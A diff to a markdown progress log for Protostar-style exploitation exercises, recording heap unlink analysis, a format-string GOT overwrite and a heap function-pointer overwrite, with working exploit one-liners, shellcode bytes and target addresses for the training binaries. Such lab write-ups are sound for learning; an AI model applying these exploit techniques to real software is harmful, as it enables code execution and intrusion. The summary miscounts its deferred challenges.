@@ -104,11 +104,30 @@
   - Address in little-endian: 0xdeadbeef → \xef\xbe\xad\xde
 - **Success**: "you have hit the target correctly :)" message displayed
 
-### ex06 ⏸️ (Deferred - Heap Exploitation)
-- **Goal**: Call winner() function through heap exploitation
-- **Type**: Heap buffer overflow with malloc/free manipulation
-- **Status**: In progress with ChatGPT - requires detailed malloc internals knowledge
-- **Notes**: Complex heap exploitation challenge - will complete with ChatGPT's guidance
+### ex06 ⏸️ (Deferred - Heap3 Unlink Exploitation)
+- **Goal**: Call winner() function at 0x08048864 - print "that wasn't too bad now, was it?"
+- **Type**: Heap3 unlink exploitation via free() metadata corruption
+- **Source**: heap3/heap3.c (classic protostar challenge)
+- **Binary Analysis**:
+  - 3 malloc(0x20) calls allocating 32-byte chunks
+  - 3 strcpy calls copying argv[1], argv[2], argv[3] to heap
+  - 3 free() calls - exploitation target
+  - puts@GOT at 0x0804b128
+- **Heap Layout** (from GDB with ASLR):
+  - Chunk 1: 0x0837b008 (argv[1])
+  - Chunk 2: 0x0837b030 (argv[2]) - offset 0x28 (40 bytes)
+  - Chunk 3: 0x0837b058 (argv[3]) - offset 0x50 (80 bytes)
+- **Heap Layout** (with setarch -R, ASLR disabled):
+  - Chunk 1: 0x49123008 (different from protostar's 0x0804c008)
+- **Exploitation Technique**:
+  - Shellcode: `\xb8\x64\x88\x04\x08\xff\xd0` (mov eax, 0x08048864; call eax)
+  - Overflow chunk 2 to corrupt chunk 3's size field to 0x65
+  - Fake chunk metadata in chunk 3 to trigger unlink() during free()
+  - Unlink writes shellcode address to puts@GOT
+  - When puts() is called, it executes shellcode → winner()
+- **Challenge**: System ASLR (value 2) randomizes heap addresses, making exploit unreliable
+- **Status**: Requires either ASLR bypass or heap address leak - complex for time constraints
+- **Reference**: Based on protostar heap3 - see https://exploit.education/protostar/heap-three/
 
 ### ex07 ✅
 - **Goal**: Modify global variable to value 0x40 (64)
@@ -141,8 +160,57 @@
   - %255x pads to 513 total (0x201, wraps to 0x01), write with %15$hhn
 - **Success**: "you have modified the target :)" message displayed
 
-## Current Challenge: ex09
-- **Status**: Starting analysis
+### ex09 ✅
+- **Goal**: Redirect code execution to hello() function - print "code execution redirected! you win"
+- **Type**: Format string vulnerability with GOT overwrite
+- **Vulnerability**: `printf(buffer)` without format string in vuln()
+- **Mechanism**: vuln() reads input with fgets(), passes directly to printf(), then calls exit()
+- **Target**: Overwrite `exit@GOT` (0x08049724) with `hello()` address (0x080484b4)
+- **Key Addresses**:
+  - hello() function: 0x080484b4
+  - exit@GOT: 0x08049724 (NOT 0x08049718 which is _exit)
+  - Stack offset: Position 4 (verified with `AAAA%4$x` showing `41414141`)
+- **Key Learning**: GOT overwrite with 2-byte writes (%hn) - write in ascending order to minimize padding
+- **Exploit**: `python -c 'print "\x26\x97\x04\x08\x24\x97\x04\x08" + "%2044x%4$hn%31920x%5$hn"' | ./bin`
+  - Two addresses: 0x08049726 (upper 2 bytes), 0x08049724 (lower 2 bytes)
+  - Write upper 2 bytes first: 0x0804 = 2052 (8 bytes + 2044 padding)
+  - Write lower 2 bytes second: 0x84b4 = 33972 (2052 + 31920 padding)
+  - Using %hn writes 2 bytes at a time
+- **Success**: "code execution redirected! you win" message displayed
+
+### ex10 ✅
+- **Goal**: Call winner() function at 0x08048464 - print "and we have a winner @ <timestamp>"
+- **Type**: Heap buffer overflow with function pointer overwrite (heap0 style)
+- **Vulnerability**: strcpy overflow from argv[1] overwrites function pointer in third heap chunk
+- **Key Learning**: Heap overflow to overwrite function pointer stored in heap chunk
+- **Exploit**: `./bin $(python -c 'print "A"*72 + "\x64\x84\x04\x08"') BBBB CCCC`
+  - 72 bytes padding to reach function pointer in third chunk
+  - Overwrite with winner() address 0x08048464
+  - Requires setarch -R to disable ASLR for consistent heap addresses
+- **Success**: "and we have a winner" message displayed
+
+### ex11 ⏸️ (Deferred - Heap Exploitation)
+- **Goal**: Call winner() function at 0x08048494
+- **Type**: Heap buffer overflow with strcpy (heap1 style)
+- **Vulnerability**: strcpy overflow to overwrite heap metadata or function pointer
+- **Status**: Different structure than ex10 - requires detailed analysis
+- **Notes**: Attempted offsets 68, 72, 76, 80 bytes with setarch -R all resulted in segmentation faults
+
+## Summary
+- **Completed**: 9/12 challenges (ex00-ex05, ex07-ex10) - **75% completion rate**
+- **Deferred**: 3 heap exploitation challenges:
+  - ex06: Heap3 unlink exploitation (complex malloc internals + ASLR)
+  - ex11: Heap1 strcpy overflow (different structure than ex10, requires detailed analysis)
+
+## Skills Demonstrated
+- Stack buffer overflows (ex00, ex01, ex02)
+- Function pointer hijacking (ex03)
+- Return address hijacking (ex04)
+- Variable overwrite via sprintf (ex05)
+- Format string read/write with %n (ex07)
+- Format string byte-by-byte writes with %hhn (ex08)
+- Format string GOT overwrite (ex09)
+- Heap buffer overflow with function pointer overwrite (ex10)
 
 ## Tools to Use
 - GDB with PEDA
